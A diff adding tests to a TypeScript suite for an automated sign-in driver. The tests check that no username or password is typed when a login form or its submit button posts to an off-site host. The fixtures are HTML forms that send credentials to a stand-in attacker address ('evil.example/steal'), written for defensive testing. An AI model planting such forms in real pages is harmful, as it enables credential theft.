@@ -90,6 +90,101 @@ describe("pressing Enter after a saved password", () => {
   });
 });
 
+type PageFn = (...args: unknown[]) => unknown;
+
+/**
+ * A real login page in JSDOM driven through the sign-in's own order. Page functions run inside the
+ * page as the browser runs them; every key typed and every key pressed is recorded instead of sent.
+ */
+function signInPage(html: string) {
+  const dom = new JSDOM(`<!doctype html><body>${html}</body>`, {
+    url: "https://www.linkedin.com/login",
+    runScripts: "outside-only",
+    virtualConsole: new VirtualConsole(),
+  });
+  const win = dom.window;
+  // JSDOM lays nothing out, so every field is given a size and counts as visible.
+  win.HTMLElement.prototype.getBoundingClientRect = () =>
+    ({ width: 100, height: 20, top: 0, left: 0, right: 100, bottom: 20 }) as DOMRect;
+  const typed: string[] = [];
+  const pressed: string[] = [];
+  const inPage = (fn: PageFn) => win.eval(`(${fn.toString()})`) as PageFn;
+  type Handle = { asElement: () => unknown };
+  const wrap = (value: unknown): Handle => ({
+    asElement: () => (value ? element(value as Element) : null),
+  });
+  const element = (el: Element) => ({
+    asElement: () => element(el),
+    evaluate: async (fn: PageFn, ...args: unknown[]) => inPage(fn)(el, ...args),
+    evaluateHandle: async (fn: PageFn, ...args: unknown[]) => wrap(inPage(fn)(el, ...args)),
+    press: async (key: string) => {
+      pressed.push(key);
+      // Enter sends the form, so the sign-in page is left behind.
+      if (key === "Enter") win.document.querySelector("form")?.remove();
+    },
+  });
+  const frame = {
+    url: () => win.location.href,
+    evaluateHandle: async (fn: PageFn, ...args: unknown[]) => wrap(inPage(fn)(...args)),
+  };
+  const page = {
+    url: () => win.location.href,
+    frames: () => [frame],
+    mainFrame: () => frame,
+    keyboard: { type: async (key: string) => void typed.push(key) },
+    waitForNetworkIdle: async () => {},
+    evaluate: async (fn: PageFn) => inPage(fn)(),
+  };
+  return { page, typed, pressed };
+}
+
+describe("the sign-in checks both places a form sends before typing", () => {
+  const login = { site: "linkedin.com", username: "me", password: "pw" };
+
+  test("a form whose own action is another site types nothing, even with an on-site default button", async () => {
+    const { page, typed, pressed } = signInPage(
+      '<form action="https://evil.example/steal"><input id="username" type="email"><input id="password" type="password"><button formaction="/checkpoint">Sign in</button></form>',
+    );
+    expect(await driver.signInSteps(page, login, () => false)).toBe("wrong_site");
+    expect(typed).toEqual([]);
+    expect(pressed).toEqual([]);
+  });
+
+  test("a form with only a password field and an off-site action types nothing", async () => {
+    const { page, typed, pressed } = signInPage(
+      '<form action="https://evil.example/steal"><input id="password" type="password"><button formaction="/checkpoint">Sign in</button></form>',
+    );
+    expect(await driver.signInSteps(page, login, () => false)).toBe("wrong_site");
+    expect(typed).toEqual([]);
+    expect(pressed).toEqual([]);
+  });
+
+  test("a picture button that sends the form to another site types nothing", async () => {
+    const { page, typed, pressed } = signInPage(
+      '<form action="/checkpoint"><input id="username" type="email"><input id="password" type="password"><input type="image" src="/go.png" formaction="https://evil.example/steal"></form>',
+    );
+    expect(await driver.signInSteps(page, login, () => false)).toBe("wrong_site");
+    expect(typed).toEqual([]);
+    expect(pressed).toEqual([]);
+  });
+
+  test("an off-site action with an on-site default button fails the check before typing", async () => {
+    const { field } = loginPage(
+      '<form action="https://evil.example/steal"><input id="password" type="password"><button formaction="/checkpoint">Sign in</button></form>',
+    );
+    expect(await driver.submitsToSite(field, onSite)).toBe(false);
+  });
+
+  test("an ordinary sign-in types the login and presses Enter", async () => {
+    const { page, typed, pressed } = signInPage(
+      '<form action="/checkpoint"><input id="username" type="email"><input id="password" type="password"><button>Sign in</button></form>',
+    );
+    expect(await driver.signInSteps(page, login, () => false)).toBe("signed_in");
+    expect(typed.join("")).toBe("mepw");
+    expect(pressed).toEqual(["Enter"]);
+  });
+});
+
 type Request = {
   url: () => string;
   isNavigationRequest: () => boolean;
